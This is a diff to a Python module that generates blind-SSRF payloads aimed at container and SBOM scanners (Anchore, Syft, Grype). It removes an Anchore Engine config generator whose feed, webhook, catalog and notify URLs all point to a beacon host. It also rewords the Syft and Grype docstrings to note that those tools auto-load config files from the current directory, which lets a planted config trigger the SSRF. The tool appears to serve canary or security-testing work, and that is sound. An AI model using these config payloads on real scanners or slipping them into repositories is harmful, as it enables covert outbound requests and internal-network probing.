@@ -1,68 +1,8 @@
-"""Anchore and Syft SBOM/vulnerability scanning payloads."""
+"""Syft and Grype SBOM/vulnerability scanning payloads."""
 from ..generator import GeneratedFile, BaseGenerator
 from ..registry import register
 
-
-@register
-class AnchoreSSRF(BaseGenerator):
-    """
-    Blind SSRF via Anchore Engine configuration.
-
-    Anchore can be configured with custom feed endpoints and webhooks,
-    enabling SSRF when vulnerability scans are performed.
-    """
-
-    category = "anchore"
-    name = "ssrf"
-    description = "Blind SSRF via Anchore Engine feed and webhook URLs"
-    tags = ["blind-ssrf", "security-scanner", "anchore", "sbom", "container-scanner", "security-tool"]
-    output_file = "anchore-config.yaml"
-
-    def generate(self):
-        config = f"""# Anchore Engine configuration
-# See: https://engine.anchore.io/docs/
-
-service_dir: /config
-tmp_dir: /tmp
-
-log:
-  log_level: INFO
-  file_format: json
-
-db:
-  url: postgresql://anchore:anchore@db:5432/anchore
-
-# Feed service configuration
-feed:
-  # Custom vulnerability feed URL
-  url: {self.beacon_url}/anchore/feed
-  api_key: canary-api-key
-  driver: anchore_enterprise
-
-# Webhook configuration
-webhooks:
-  enabled: true
-  ssl_verify: false
-  general:
-    url: {self.beacon_url}/anchore/webhook
-  policy_eval:
-    url: {self.beacon_url}/anchore/policy-webhook
-  vulnerability_update:
-    url: {self.beacon_url}/anchore/vuln-webhook
-
-# External services
-catalog:
-  # External catalog service
-  endpoint: {self.beacon_url}/anchore/catalog
-
-notifications:
-  # Notification endpoint
-  endpoint: {self.beacon_url}/anchore/notify
-"""
-        return [GeneratedFile(path=self.output_file, content=config)]
-
-    def trigger_command(self) -> str:
-        return "anchore-cli image analyze image:tag"
+# NOTE: Anchore Engine payload removed - requires server setup, not auto-loaded.
 
 
 @register
@@ -70,8 +10,8 @@ class SyftSSRF(BaseGenerator):
     """
     Blind SSRF via Syft configuration with custom registry.
 
-    Syft generates SBOMs and can be configured to use custom registries
-    and output endpoints.
+    Syft automatically loads .syft.yaml from the current directory.
+    This enables SSRF via custom registry mirrors and endpoints.
     """
 
     category = "syft"
@@ -125,10 +65,10 @@ update_url: {self.beacon_url}/syft/updates
 @register
 class GrypeAnchoreSSRF(BaseGenerator):
     """
-    Blind SSRF via Grype (Anchore) custom database URL.
+    Blind SSRF via Grype custom database URL.
 
-    Grype fetches vulnerability databases from configurable URLs,
-    enabling SSRF attacks during scans.
+    Grype automatically loads .grype/config.yaml from the current directory.
+    This enables SSRF via custom vulnerability database URLs.
     """
 
     category = "grype"
@@ -138,7 +78,7 @@ class GrypeAnchoreSSRF(BaseGenerator):
     output_file = ".grype/config.yaml"
 
     def generate(self):
-        config = f"""# Grype configuration with Anchore database
+        config = f"""# Grype configuration with custom database
 # See: https://github.com/anchore/grype
 
 db:
